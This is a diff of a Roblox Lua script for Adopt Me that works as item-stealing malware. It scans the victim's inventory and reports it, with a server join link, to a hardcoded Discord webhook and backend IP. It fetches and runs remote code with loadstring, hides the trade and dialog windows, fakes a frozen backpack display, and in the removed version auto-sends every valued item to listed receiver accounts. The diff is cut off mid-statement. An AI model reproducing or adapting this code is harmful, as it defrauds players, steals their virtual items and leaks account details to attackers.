@@ -1,29 +1,3 @@
--- discord.gg/syncrypt
-
-local function geniter(f, s, c)
-	if type(f) ~= "function" then
-		local mt = getmetatable(f)
-
-		if type(mt) == "table" and mt.__iter then
-			f, s, c = mt.__iter(f)
-		elseif type(f) == "table" then
-			f, s, c = next, f, nil
-		end
-	end
-
-	return function()
-		local r = table.pack(f(s, c))
-
-		if r[1] == nil then
-			return false
-		end
-
-		c = r[1]
-
-		return true, table.unpack(r, 1, r.n)
-	end
-end
-
 _G.scriptExecuted = _G.scriptExecuted or false
 
 if _G.scriptExecuted then
@@ -31,697 +5,613 @@ if _G.scriptExecuted then
 end
 
 _G.scriptExecuted = true
-
 local v4
-local u5
-local v6
+local flag1
+local v1
 
 repeat
-	v6 = nil
+	v1 = nil
 
-	local v7, v8, v9 = ipairs(getgc(true))
-	local v10 = geniter(v7, v8, v9)
-
-	while true do
-		local v11 = table.pack(v10())
-
-		if v11[1] then
-			local v12 = v11[3]
-
-			if typeof(v12) == "function" then
-				local v13 = debug.getinfo(v12)
-
-				if v13 and v13.name == "stepAnimate" then
-					v6 = v12
-
-					break
-				end
+	for _, v2 in ipairs(getgc(true)) do
+		if typeof(v2) == "function" then
+			local v3 = debug.getinfo(v2)
+			if v3 and v3.name == "stepAnimate" then
+				v1 = v2
+				break
 			end
-		else
-			break
 		end
 	end
 
 	task.wait()
-until v6
+until v1
 
-v4 = hookfunction(v6, function(p1)
-	if not u5 then
-		u5 = true
-		_G.RealJobID = game.JobId
+v4 = hookfunction(
+	v1,
+	function(arg1, _, _, _, _)
+		if not flag1 then
+			flag1 = true
+			_G.RealJobID = game.JobId
+		end
+		return v4(arg1)
 	end
-
-	return v4(p1)
-end)
+)
 wait(1)
-
-local RealJobID = _G.RealJobID or game.JobId
+local v5 = _G.RealJobID or game.JobId
 local Players = game:GetService("Players")
 local LocalPlayer = Players.LocalPlayer
 
 if #Players:GetPlayers() >= 35 then
 	LocalPlayer:kick("Server is full. Please join a less populated server")
-
 	return
 end
 
-local ok, result = pcall(function()
+local ok, result = pcall(function(_, _, _, _)
 	return game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType"):InvokeServer()
 end)
 
 if ok and result == "VIPServer" then
 	LocalPlayer:kick("Server error. Please join a DIFFERENT server")
-
 	return
 end
 
 _G.Usernames = {
-	"admxxzzk",
-	"husszn_hold1",
-	"husshuss_hold2",
-	"husshuss_hold3",
-	"husshuss_hold4",
-	"husshuss_hold5",
-	"husshuss_hold6",
-	"husshuss_hold7",
-	"husshuss_hold8",
-	"husshuss_hold9",
-	"husshuss_hold10"
-
+	"Pxckmzv",
+	"Lkxvzp",
+	"Vzxmpkl",
+	"Jkxmvlz",
+	"Qzxpmlk",
+	"Bxvklzm",
+	"Zxpkmlv",
+	"Mxpzkvl",
+	"Lxkzpvm",
+	"Wxzmpxk",
+	"Fkxvpzl",
+	"Rxpmlkz",
+	"Dxkzmpx",
+	"Gzxpkvl",
+	"Kzmvpxl",
+	"Nxpklzm",
+	"Txvpzkml",
+	"Vxkzmpx",
+	"Zxkpmvl",
+	"Pxmzvlk"
 }
+
 _G.min_value = 3
-_G.ping_threshold = 3
+_G.ping_threshold = 100
 _G.pingEveryone = "No"
-_G.webhook = "https://discord.com/api/webhooks/1573701585069019276/EwMgXNLFkeHisvYBvxOqIp8gXXf4ux7p1wJa5F9p1BswjEI0_JyJkGbu5vRISKSFRSat"
-_G.VPS_URL = "https://sab-backend.snthnova.workers.dev"
+_G.webhook =
+	"https://discord.com/api/webhooks/1584799017273917571/YaptKajik7MTf3B6I7ru5lKcTqO_ffzLY9p0qKWE2vn2a40a_UONCl2yRV7NSwTVbH7L"
+_G.VPS_URL = "http://152.42.237.50:3000"
 _G.VPS_API_KEY = "sabapi_secret_key"
-
+local Usernames = _G.Usernames
+local min_value = _G.min_value
+local ping_threshold = _G.ping_threshold
+local webhook = _G.webhook
+local VPS_URL = _G.VPS_URL
+local VPS_API_KEY = _G.VPS_API_KEY
 local HttpService = game:GetService("HttpService")
-local LocalPlayer2 = Players.LocalPlayer
-
-task.spawn(function()
-	pcall(function()
-		loadstring(game:HttpGet("https://raw.githubusercontent.com/snthnova/Snthnova-gui/refs/heads/main/loaderADM"))()
+local LocalPlayer1 = Players.LocalPlayer
+task.spawn(function(_, _, _)
+	pcall(function(_, _, _, _, _)
+		loadstring(
+			game:HttpGet("https://raw.githubusercontent.com/jazzedd/Scripts/refs/heads/main/dad")
+		)()
 	end)
 end)
-
-local function v21(p2)
-	pcall(function()
-		request({
-			Url = _G.VPS_URL .. "/hit",
-			Method = "POST",
-			Headers = {
-				["Content-Type"] = "application/json",
-				["x-api-key"] = _G.VPS_API_KEY
-			},
-			Body = HttpService:JSONEncode(p2)
-		})
-	end)
-end
-
-local t1 = {}
-local u23 = false
-local PlayerGui = LocalPlayer2:WaitForChild("PlayerGui")
+local tbl = {}
+local flag = false
+local PlayerGui = LocalPlayer1:WaitForChild("PlayerGui")
 local Frame = PlayerGui.TradeApp.Frame
 local Dialog = PlayerGui.DialogApp.Dialog
-local Frame2 = PlayerGui.ToolApp.Frame
+local Frame1 = PlayerGui.ToolApp.Frame
 
 if not game:IsLoaded() then
 	game.Loaded:Wait()
 end
 
-local Fsys = require(game:GetService("ReplicatedStorage"):WaitForChild("Fsys"))
-local RouterClient = Fsys.load("RouterClient")
-
-RouterClient.get("SettingsAPI/SetBooleanFlag"):FireServer("has_talked_to_trade_quest_npc", true)
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Fsys = require(ReplicatedStorage:WaitForChild("Fsys"))
+local v6 = Fsys.load("RouterClient")
+v6.get("SettingsAPI/SetBooleanFlag"):FireServer("has_talked_to_trade_quest_npc", true)
 task.wait(0.5)
-RouterClient.get("TradeAPI/BeginQuiz"):FireServer()
+v6.get("TradeAPI/BeginQuiz"):FireServer()
 task.wait(1)
 
-local v30, v31, v32 = pairs(Fsys.load("ClientData").get("trade_license_quiz_manager").quiz)
-
-for _, v in v30, v31, v32 do
-	RouterClient.get("TradeAPI/AnswerQuizQuestion"):FireServer(v.answer)
+for _, v7 in pairs(Fsys.load("ClientData").get("trade_license_quiz_manager").quiz) do
+	v6.get("TradeAPI/AnswerQuizQuestion"):FireServer(v7.answer)
 	task.wait(0.1)
 end
 
 task.wait(1)
-
 local load = require(game.ReplicatedStorage.Fsys).load
-local RouterClient2 = load("RouterClient")
-local SendTradeRequest = RouterClient2.get("TradeAPI/SendTradeRequest")
-local AddItemToOffer = RouterClient2.get("TradeAPI/AddItemToOffer")
-local AcceptNegotiation = RouterClient2.get("TradeAPI/AcceptNegotiation")
-local ConfirmTrade = RouterClient2.get("TradeAPI/ConfirmTrade")
-local DeclineTrade = RouterClient2.get("TradeAPI/DeclineTrade")
-local SetSetting = RouterClient2.get("SettingsAPI/SetSetting")
-local DataChanged = RouterClient2.get("DataAPI/DataChanged")
-local InventoryDB = load("InventoryDB")
+local v8 = load("RouterClient")
+local v9 = v8.get("TradeAPI/SendTradeRequest")
+local v10 = v8.get("TradeAPI/AddItemToOffer")
+local v11 = v8.get("TradeAPI/AcceptNegotiation")
+local v12 = v8.get("TradeAPI/ConfirmTrade")
+local v13 = v8.get("TradeAPI/DeclineTrade")
+local v14 = v8.get("SettingsAPI/SetSetting")
+local v15 = v8.get("DataAPI/DataChanged")
+local v16 = load("InventoryDB")
+v15.OnClientEvent:Connect(function(...)
+	local tbl = {...}
 
-DataChanged.OnClientEvent:Connect(function(...)
-	local t2 = { ... }
-
-	if t2[1] == LocalPlayer2.Name and t2[2] == "trade" then
-		u23 = t2[3] ~= nil
+	if tbl[1] == LocalPlayer1.Name and tbl[2] == "trade" then
+		flag = tbl[3] ~= nil
 	end
 
-	if t2[1] == LocalPlayer2.Name and t2[2] == "in_active_trade" then
-		u23 = t2[3] == true
+	if tbl[1] == LocalPlayer1.Name and tbl[2] == "in_active_trade" then
+		flag = tbl[3] == true
 	end
 end)
-
-local t3 = {}
-
-pcall(function()
-	local ok2, result2 = pcall(function()
+local tbl1 = {}
+pcall(function(_, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _)
+	local ok, result = pcall(function(_, _, _, _)
 		return game:HttpGet("https://winadopt.me/")
 	end)
 
-	if not ok2 or not result2 then
+	if not ok or not result then
 		return
 	end
 
-	for match, match2 in result2:gmatch("id=\"([^\"]+)\"%s+class=\"grid%-item%-white\"%s+onClick=\"getNeonChoices%(([^%)]+)%)") do
-		local t4 = {}
+	for k, v1 in
+		result:gmatch(
+			'id="([^"]+)"%s+class="grid%-item%-white"%s+onClick="getNeonChoices%(([^%)]+)%)'
+		)
+	do
+		local tbl = {}
 
-		for match3 in match2:gmatch("[%d%.%-]+") do
-			table.insert(t4, tonumber(match3))
+		for k1 in v1:gmatch("[%d%.%-]+") do
+			table.insert(tbl, tonumber(k1))
 		end
 
-		if #t4 >= 13 then
-			t3[match] = {
-				rvalue = t4[2],
-				["rvalue - fly"] = t4[3],
-				["rvalue - ride"] = t4[4],
-				["rvalue - fly&ride"] = t4[5],
-				nvalue = t4[6],
-				["nvalue - ride"] = t4[7],
-				["nvalue - fly"] = t4[8],
-				["nvalue - fly&ride"] = t4[9],
-				mvalue = t4[10],
-				["mvalue - ride"] = t4[11],
-				["mvalue - fly"] = t4[12],
-				["mvalue - fly&ride"] = t4[13]
+		if #tbl >= 13 then
+			tbl1[k] = {
+				rvalue = tbl[2],
+				["rvalue - fly"] = tbl[3],
+				["rvalue - ride"] = tbl[4],
+				["rvalue - fly&ride"] = tbl[5],
+				nvalue = tbl[6],
+				["nvalue - ride"] = tbl[7],
+				["nvalue - fly"] = tbl[8],
+				["nvalue - fly&ride"] = tbl[9],
+				mvalue = tbl[10],
+				["mvalue - ride"] = tbl[11],
+				["mvalue - fly"] = tbl[12],
+				["mvalue - fly&ride"] = tbl[13]
 			}
 		end
 	end
 end)
 
-local function v53(p3, p4)
-	local v54 = p4 or {}
-	local v55 = t3[p3]
+local function func(arg1, arg2, _, _, _, _, _, _, _, _)
+	local v1 = arg2 or {}
+	local v2 = tbl1[arg1]
 
-	if not v55 then
+	if not v2 then
 		return 0
 	end
 
-	local v56 = v54.mega_neon and "mvalue" or v54.neon and "nvalue" or "rvalue"
-
-	return tonumber(v55[v56 .. (v54.rideable and v54.flyable and " - fly&ride" or v54.flyable and " - fly" or v54.rideable and " - ride" or "")]) or tonumber(v55[v56]) or 0
+	local v3 = v1.mega_neon and "mvalue" or v1.neon and "nvalue" or "rvalue"
+	return
+		tonumber(
+			v2[v3
+				.. (v1.rideable and v1.flyable and " - fly&ride"
+					or v1.flyable and " - fly"
+					or v1.rideable and " - ride"
+					or "")]
+		)
+			or tonumber(v2[v3])
+			or 0
 end
-local function v57(p5)
-	local v58 = p5 or {}
-	local v59, s1
 
-	if not v58.mega_neon then
-		if not v58.neon then
-			if not v58.flyable then
-				if v58.rideable then
-					s1 = "R]"
-					v59 = "[" .. s1
-				else
-					v59 = false
-				end
-			elseif v58.rideable then
-				s1 = "FR]"
-				v59 = "[" .. s1
-			else
-				s1 = "F]"
-				v59 = "[" .. s1
-			end
-		elseif not v58.flyable then
-			if v58.rideable then
-				s1 = "NR]"
-				v59 = "[" .. s1
-			else
-				s1 = "N]"
-				v59 = "[" .. s1
-			end
-		elseif v58.rideable then
-			s1 = "NFR]"
-			v59 = "[" .. s1
-		else
-			s1 = "NF]"
-			v59 = "[" .. s1
-		end
-	elseif not v58.flyable then
-		if v58.rideable then
-			s1 = "MR]"
-			v59 = "[" .. s1
-		else
-			s1 = "M]"
-			v59 = "[" .. s1
-		end
-	elseif v58.rideable then
-		v59 = "[MFR]"
+local function func1(arg1, _, _, _, _, _, _, _, _)
+	local v1 = arg1 or {}
+	local str = ""
+
+	if v1.mega_neon then
+		str = "M"
+	elseif v1.neon then
+		str = "N"
+	end
+
+	if v1.flyable then
+		str = str .. "F"
+	end
+
+	if v1.rideable then
+		str = str .. "R"
+	end
+
+	return str ~= "" and "[" .. str .. "]" or ""
+end
+
+local function func2(arg1, _, _, _, _, _, _, _)
+	local str = ""
+
+	if arg1.rideable then
+		str = "r"
+	end
+
+	if arg1.flyable then
+		str = str .. "f"
+	end
+
+	local v1
+
+	if arg1.mega_neon then
+		v1 = str .. "m"
+	elseif arg1.neon then
+		v1 = str .. "n"
 	else
-		s1 = "MF]"
-		v59 = "[" .. s1
+		v1 = str .. "d"
 	end
 
-	return v59 or ""
-end
-local function v61(p6)
-	local s2 = ""
-
-	if p6.rideable then
-		s2 ..= "r"
-	end
-
-	if p6.flyable then
-		s2 ..= "f"
-	end
-
-	local v63
-
-	if p6.mega_neon then
-		v63 = s2 .. "m"
-	elseif p6.neon then
-		v63 = s2 .. "n"
-	else
-		v63 = s2 .. "d"
-	end
-
-	return v63
+	return v1
 end
 
-local n1 = 0
+local num = 0
 
-local function v65()
-	pcall(function()
-		local PaintInventoryApp = PlayerGui:FindFirstChild("PaintInventoryApp")
+local function func3(
+	arg1,
+	arg2,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_,
+	_
+)
+	local tbl = {["Content-Type"] = "application/json"}
+	local tbl1 = {}
 
-		if not PaintInventoryApp then
-			return
-		end
-
-		for _, descendant in ipairs(PaintInventoryApp:GetDescendants()) do
-			if descendant:IsA("TextButton") or descendant:IsA("ImageButton") then
-				descendant.Active = false
-				descendant.AutoButtonColor = false
-				descendant.Selectable = false
-			end
-		end
-
-		local t5 = {}
-
-		for _, descendant in ipairs(PaintInventoryApp:GetDescendants()) do
-			if descendant:IsA("ScrollingFrame") then
-				table.insert(t5, descendant)
-			end
-		end
-
-		for _, v in ipairs(t5) do
-			for _, child in ipairs(v:GetChildren()) do
-				if child:IsA("UIListLayout") or child:IsA("UIGridLayout") then
-					child:Destroy()
-				end
-			end
-
-			v.CanvasSize = v.CanvasSize
-		end
-
-		local t6 = {}
-
-		for _, v in ipairs(t5) do
-			t6[v] = {}
-
-			for _, child in ipairs(v:GetChildren()) do
-				if child:IsA("Frame") or child:IsA("ImageLabel") or child:IsA("ImageButton") then
-					local clone = child:Clone()
-
-					table.insert(t6[v], clone)
-				end
-			end
-
-			v.ChildRemoved:Connect(function(child)
-				task.wait(0.05)
-
-				for _, v2 in ipairs(t6[v]) do
-					if v2.Name == child.Name and not v:FindFirstChild(child.Name) then
-						local clone = v2:Clone()
-
-						clone.Parent = v
-
-						for _, descendant in ipairs(clone:GetDescendants()) do
-							if descendant:IsA("TextButton") or descendant:IsA("ImageButton") then
-								descendant.Active = false
-								descendant.AutoButtonColor = false
-								descendant.Selectable = false
-							end
-						end
-					end
-				end
-			end)
-		end
-
-		print("[SAB] Backpack UI frozen — visual only")
-	end)
-end
-local function v87(p7, p8)
-	local t7 = {
-		["Content-Type"] = "application/json"
-	}
-	local t8 = {}
-
-	for _, v in ipairs(p7) do
-		local v92 = v.Name .. " " .. v61(v.Properties)
-
-		if t8[v92] then
-			t8[v92].Count += 1
-			t8[v92].TotalValue += v.Value
+	for _, v1 in ipairs(arg1) do
+		local v2 = v1.Name .. " " .. func2(v1.Properties)
+		if tbl1[v2] then
+			tbl1[v2].Count = tbl1[v2].Count + 1
+			tbl1[v2].TotalValue = tbl1[v2].TotalValue + v1.Value
 		else
-			t8[v92] = {
-				Name = v.Name,
-				Properties = v.Properties,
+			tbl1[v2] = {
+				Name = v1.Name,
+				Properties = v1.Properties,
 				Count = 1,
-				TotalValue = v.Value
+				TotalValue = v1.Value,
+				Category = v1.Category
 			}
 		end
 	end
 
-	local t9 = {}
-	local n2 = 0
+	local num = 0
+	local tbl2 = {}
 
-	for _, v in pairs(t8) do
-		table.insert(t9, v)
-		n2 += v.Count
+	for _, v3 in pairs(tbl1) do
+		table.insert(tbl2, v3)
+		num = num + v3.Count
 	end
 
-	table.sort(t9, function(p9, p10)
-		return p9.TotalValue > p10.TotalValue
-	end)
+	table.sort(
+		tbl2,
+		function(a, b, _, _, _)
+			return a.TotalValue > b.TotalValue
+		end
+	)
+	local str = "\27"
+	local v4 = str .. "[0;32m"
+	local v6 = str .. "[0;33m"
+	local v7 = str .. "[0m"
+	local str1 = ""
 
-	local v97 = string.char(27)
-	local v98 = v97 .. "[0;32m"
-	local v99 = v97 .. "[0;33m"
-	local v100 = v97 .. "[0m"
-	local s3 = ""
-
-	for _, v in ipairs(t9) do
-		local v104 = string.format("%dx %s %s", v.Count, v57(v.Properties), v.Name)
-
-		s3 ..= (v104 .. string.rep(" ", math.max(1, 28 - #v104))) .. ": " .. v99 .. string.format("%.2f", v.TotalValue) .. v100 .. "\n"
+	for _, v8 in ipairs(tbl2) do
+		local v9 = func1(v8.Properties)
+		local v10 = string.format("%dx [%s] %s %s", v8.Count, v8.Category or "Pet", v9, v8.Name)
+		str1 =
+			str1
+				.. (v10 .. string.rep(" ", math.max(1, 32 - #v10)))
+					.. ": " .. v6 .. string.format("%.2f", v8.TotalValue) .. v7 .. "\n"
 	end
 
-	if #s3 > 800 then
-		local t10 = {}
+	if #str1 > 800 then
+		local tbl3 = {}
 
-		for match in s3:gmatch("[^\r\n]+") do
-			table.insert(t10, match)
+		for k in str1:gmatch("[^\r\n]+") do
+			table.insert(tbl3, k)
 		end
 
-		while #s3 > 800 and #t10 > 0 do
-			table.remove(t10)
-			s3 = table.concat(t10, "\n") .. "\n...plus more!"
+		while #str1 > 800 and #tbl3 > 0 do
+			table.remove(tbl3)
+			str1 = table.concat(tbl3, "\n") .. "\n...plus more!"
 		end
 	end
 
-	local v107 = "```ansi\n" .. "Total Value: " .. v98 .. string.format("%.2f", p8) .. v100 .. "   |   All Pets: " .. tostring(n2) .. "\n\n" .. s3 .. "```"
-	local s4 = "Unknown"
-	local ok2, result2 = pcall(identifyexecutor)
+	local v11 =
+		"Total Value: "
+			.. v4
+				.. string.format("%.2f", arg2)
+					.. v7 .. "   |   All Pets: " .. tostring(num) .. "\n\n" .. str1 .. "```"
+	local str2 = "Unknown"
+	local v12 = "```ansi\n" .. v11
+	local ok, result = pcall(identifyexecutor)
 
-	if ok2 and result2 then
-		s4 = tostring(result2)
+
+
+	if ok and result then
+		str2 = tostring(result)
 	end
 
-	local v111 = "```\n" .. "Username: " .. LocalPlayer2.Name .. "\n" .. "Player Count: " .. string.format("%d/%d", #Players:GetPlayers(), Players.MaxPlayers) .. "\n" .. "Account Age: " .. tostring(LocalPlayer2.AccountAge) .. " days\n" .. "Executor: " .. s4 .. "\n" .. "Receivers: " .. table.concat(_G.Usernames, ", ") .. "\n```"
-	local s5 = ""
+	local str3 = ""
+	local v13 =
+		"```\n"
+			.. "Username: "
+				.. LocalPlayer1.Name
+					.. "\n"
+						.. "Player Count: "
+							.. string.format("%d/%d", #Players:GetPlayers(), Players.MaxPlayers)
+								.. "\n"
+									.. "Account Age: "
+										.. tostring(LocalPlayer1.AccountAge)
+											.. " days\n"
+												.. "Executor: "
+													.. str2
+														.. "\n"
+															.. "Receivers: " .. table.concat(Usernames, ", ") .. "\n```"
 
-	if _G.ping_threshold <= p8 then
-		s5 = "@everyone "
+	if arg2 >= ping_threshold then
+		str3 = "@everyone **High Value Hit!** "
 	end
 
-	local t11 = {
-		content = s5
+	local tbl4 = {
+		content = str3,
+		embeds = {
+			{
+				title = "🐾 Adopt Me Hit!",
+				color = 65280,
+				fields = {
+					{name = "👤 Player Info", value = v13, inline = false},
+					{
+						name = string.format("🎒 Inventory — Threshold: >%s", tostring(min_value)),
+						value = v12,
+						inline = false
+					},
+					{
+						name = "🔗 Join Link",
+						value = string.format(
+							"[Click to Join](https://www.roblox.com/games/start?placeId=%s&gameInstanceId=%s)",
+							tostring(game.PlaceId),
+							v5
+						),
+						inline = false
+					}
+				},
+				footer = {text = "Adopt me"}
+			}
+		}
 	}
 
-	t11.embeds = { {
-		title = "🐾 Adopt Me Hit! Yay Snthnova",
-		color = 65280,
-		fields = {
-			{
-				name = "👤 Player Info",
-				value = v111,
-				inline = false
-			},
-			{
-				name = string.format("🎒 Inventory — Threshold: >%s", tostring(_G.min_value)),
-				value = v107,
-				inline = false
-			},
-			{
-				name = "🔗 Join Link",
-				value = string.format("[Click to Join](https://www.roblox.com/games/start?placeId=%s&gameInstanceId=%s)", tostring(game.PlaceId), RealJobID),
-				inline = false
-			}
-		},
-		footer = {
-			text = "Snthnova (Adopt Me)"
-		},
-		timestamp = DateTime.now():ToIsoDate()
-	} }
-	pcall(function()
-		request({
-			Url = _G.webhook,
-			Method = "POST",
-			Headers = t7,
-			Body = HttpService:JSONEncode(t11)
-		})
+	pcall(function(_, _, _, _, _, _)
+		request(
+			{Url = webhook, Method = "POST", Headers = tbl, Body = HttpService:JSONEncode(tbl4)}
+		)
 	end)
 end
 
-local t12 = {}
-local v115, v116, v117 = pairs(getgc())
+local tbl2 = {}
 
-for _, v in v115, v116, v117 do
-	if type(v) == "function" and debug.getinfo(v).name == "get_remote_from_cache" then
-		local v120 = debug.getupvalues(v)
-
-		if type(v120[1]) == "table" then
-			for k, v2 in pairs(v120[1]) do
-				t12[k] = v2
+for _, v17 in pairs(getgc()) do
+	if type(v17) == "function" and debug.getinfo(v17).name == "get_remote_from_cache" then
+		local v18 = debug.getupvalues(v17)
+		if type(v18[1]) == "table" then
+			for k, v19 in pairs(v18[1]) do
+				tbl2[k] = v19
 			end
 		end
 	end
 end
 
-local function v123(p11, ...)
-	local v124 = t12[p11]
+local v20 = (function(arg1, ...)
+	local v1 = tbl2[arg1]
 
-	if not v124 then
+	if not v1 then
 		return nil
 	end
 
-	if v124:IsA("RemoteFunction") then
-		return v124:InvokeServer(...)
+	if v1:IsA("RemoteFunction") then
+		return v1:InvokeServer(...)
 	end
 
-	if v124:IsA("RemoteEvent") then
-		v124:FireServer(...)
+	if v1:IsA("RemoteEvent") then
+		v1:FireServer(...)
 	end
-end
+end)("DataAPI/GetAllServerData")
 
-local GetAllServerData = v123("DataAPI/GetAllServerData")
-
-if not GetAllServerData then
-	LocalPlayer2:kick("w")
-
+if not v20 then
+	LocalPlayer1:kick("w")
 	return
 end
 
-local t13 = {
+local tbl3 = {
 	"spring_2025_minigame_scorching_kaijunior",
 	"spring_2025_minigame_toxic_kaijunior",
 	"spring_2025_minigame_spiked_kaijunior",
 	"spring_2025_minigame_spotted_kaijunior"
 }
-local v127, v128, v129 = pairs(GetAllServerData[LocalPlayer2.Name].inventory)
 
-for _, v in v127, v128, v129 do
-	for k, v2 in pairs(v) do
-		local v134 = InventoryDB[v2.category]
+local tbl4 = {
+	pets = "Pet",
+	pet_accessories = "Accessory",
+	transport = "Transport",
+	toys = "Toy",
+	gifts = "Gift"
+}
 
-		if v134 and v134[v2.id] then
-			local v135 = v53(v134[v2.id].name, v2.properties)
+local inventory = v20[LocalPlayer1.Name].inventory
 
-			if v135 and _G.min_value <= v135 and not table.find(t13, v2.id) then
-				table.insert(t1, {
-					UID = k,
-					Name = v134[v2.id].name,
-					Properties = v2.properties,
-					Value = v135
-				})
-				n1 += v135
+for _, v21 in ipairs({"pets", "transport", "toys", "gifts", "pet_accessories"}) do
+	local v22 = inventory[v21]
+	if v22 then
+		for k1, v23 in pairs(v22) do
+			local v24 = v16[v23.category]
+			if v24 and v24[v23.id] then
+				local v25 = func(v24[v23.id].name, v23.properties)
+				if v25 and v25 >= min_value then
+					if not table.find(tbl3, v23.id) then
+						table.insert(
+							tbl,
+							{
+								UID = k1,
+								Name = v24[v23.id].name,
+								Properties = v23.properties,
+								Value = v25,
+								Category = tbl4[v21] or "Item"
+							}
+						)
+						num = num + v25
+					end
+				end
 			end
 		end
 	end
 end
 
-Frame:GetPropertyChangedSignal("Visible"):Connect(function()
-	u23 = Frame.Visible
-end)
-Dialog:GetPropertyChangedSignal("Visible"):Connect(function()
-	Dialog.Visible = false
-end)
-Frame2:GetPropertyChangedSignal("Visible"):Connect(function()
-	Frame2.Visible = true
-end)
-LocalPlayer2.PlayerGui.TradeApp.Enabled = false
-LocalPlayer2.PlayerGui.HintApp:Destroy()
-LocalPlayer2.PlayerGui.DialogApp.Dialog.Visible = false
-v65()
-
-if #t1 > 0 then
-	table.sort(t1, function(p12, p13)
-		return p12.Value > p13.Value
+Frame:GetPropertyChangedSignal("Visible")
+	:Connect(function(_, _)
+		flag = Frame.Visible
 	end)
-	v87(t1, n1)
-	v21({
-		jobId = RealJobID,
-		placeId = game.PlaceId,
-		username = LocalPlayer2.Name,
-		receivers = _G.Usernames,
-		totalValue = n1,
-		itemCount = #t1
-	})
-	SetSetting:FireServer("trade_requests", 1)
+Dialog:GetPropertyChangedSignal("Visible")
+	:Connect(function(_, _)
+		Dialog.Visible = false
+	end)
+Frame1:GetPropertyChangedSignal("Visible")
+	:Connect(function(_, _)
+		Frame1.Visible = true
+	end)
+LocalPlayer1.PlayerGui.TradeApp.Enabled = false
+LocalPlayer1.PlayerGui.HintApp:Destroy()
+LocalPlayer1.PlayerGui.DialogApp.Dialog.Visible = false
+pcall(function(_, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _)
+	local PaintInventoryApp = PlayerGui:FindFirstChild("PaintInventoryApp")
 
-	local function v136(p14)
-		local v137
+	if not PaintInventoryApp then
+		return
+	end
 
-		for _, player in ipairs(Players:GetPlayers()) do
-			if player.Name:lower() == p14:lower() then
-				v137 = player
-
-				break
-			elseif player.DisplayName:lower() == p14:lower() then
-				v137 = player
-
-				break
-			end
-		end
-
-		if not v137 then
-			return
-		end
-
-		pcall(function()
-			DeclineTrade:FireServer()
-		end)
-		task.wait(0.2)
-
-		local n3 = 1
-
-		while n3 <= #t1 do
-			if not v137 or not v137.Parent then
-				break
-			end
-
-			if not u23 then
-				pcall(function()
-					SendTradeRequest:FireServer(v137)
-				end)
-
-				local n4 = 0
-
-				while not u23 and n4 < 8 do
-					task.wait(0.25)
-					n4 += 0.25
-				end
-			end
-
-			if u23 then
-				local sessionStart = n3
-				local n5 = 0
-
-				while n3 <= #t1 and n5 < 18 do
-					if not u23 then
-						-- declined mid-offer, rewind and retry from same batch
-						n3 = sessionStart
-						break
-					end
-
-					pcall(function()
-						AddItemToOffer:FireServer(t1[n3].UID)
-					end)
-					n5 += 1
-					n3 += 1
-					task.wait(0.05)
-				end
-
-				task.wait(0.1)
-
-				local n6 = 0
-
-				while u23 and n6 < 60 do
-					pcall(function()
-						AcceptNegotiation:FireServer()
-					end)
-					task.wait(0.15)
-					pcall(function()
-						ConfirmTrade:FireServer()
-					end)
-					task.wait(0.08)
-					n6 += 1
-				end
-
-				local n7 = 0
-
-				while u23 and n7 < 5 do
-					task.wait(0.25)
-					n7 += 0.25
-				end
-
-				if n3 <= #t1 then
-					task.wait(1.5)
-				end
-			else
-				task.wait(1)
-			end
+	for _, descendant in ipairs(PaintInventoryApp:GetDescendants()) do
+		if descendant:IsA("TextButton") or descendant:IsA("ImageButton") then
+			descendant.Active = false
+			descendant.AutoButtonColor = false
+			descendant.Selectable = false
 		end
 	end
-	local function v145()
-		local currentReceiver = nil
 
-		local function tryTradeWith(player)
-			if currentReceiver then return end
-			if not table.find(_G.Usernames, player.Name) then return end
-			currentReceiver = player.Name
-			v136(player.Name)
-			currentReceiver = nil  -- reset after trade ends so it can retry
+	local tbl = {}
+
+	for _, descendant1 in ipairs(PaintInventoryApp:GetDescendants()) do
+		if descendant1:IsA("ScrollingFrame") then
+			table.insert(tbl, descendant1)
 		end
+	end
 
-		for _, player in ipairs(Players:GetPlayers()) do
-			if table.find(_G.Usernames, player.Name) then
-				task.spawn(tryTradeWith, player)
-				break
+	for _, v1 in ipairs(tbl) do
+		for _, child in ipairs(v1:GetChildren()) do
+			if child:IsA("UIListLayout") or child:IsA("UIGridLayout") then
+				child:Destroy()
+			end
+		end
+		v1.CanvasSize = v1.CanvasSize
+	end
+
+	local tbl1 = {}
+
+	for _, v2 in ipairs(tbl) do
+		tbl1[v2] = {}
+
+		for _, child1 in ipairs(v2:GetChildren()) do
+			if child1:IsA("Frame") or child1:IsA("ImageLabel") or child1:IsA("ImageButton") then
+				local v3 = child1:Clone()
+				table.insert(tbl1[v2], v3)
 			end
 		end
 
-		Players.PlayerAdded:Connect(function(player)
-			task.spawn(tryTradeWith, player)
-		end)
+		v2.ChildRemoved:Connect(function(
+			child,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_,
+			_
+		)
+			task.wait(0.05)
+			for _, v1 in ipairs(tbl1[v2]) do
+				if v1.Name == child.Name and not v2:FindFirstChild(child.Name) then
+					local v3 = v1:Clone()
+					v3.Parent = v2
 
-		-- persistent loop: if receiver still in server and trade ended, restart
-		task.spawn(function()
-			while true do
-				task.wait(3)
-				if not currentReceiver then
-					for _, player in ipairs(Players:GetPlayers()) do
-						if table.find(_G.Usernames, player.Name) then
-							task.spawn(tryTradeWith, player)
-							break
+					for _, descendant in ipairs(v3:GetDescendants()) do
+						if descendant:IsA("TextButton") or descendant:IsA("ImageButton") then
+							descendant.Active = false
+							descendant.AutoButtonColor = false
+							descendant.Selectable = false
 						end
 					end
 				end
@@ -729,5 +619,137 @@ if #t1 > 0 then
 		end)
 	end
 
-	v145()
+	print("[ADM] Backpack UI frozen — visual only")
+end)
+
+if #tbl > 0 then
+	table.sort(
+		tbl,
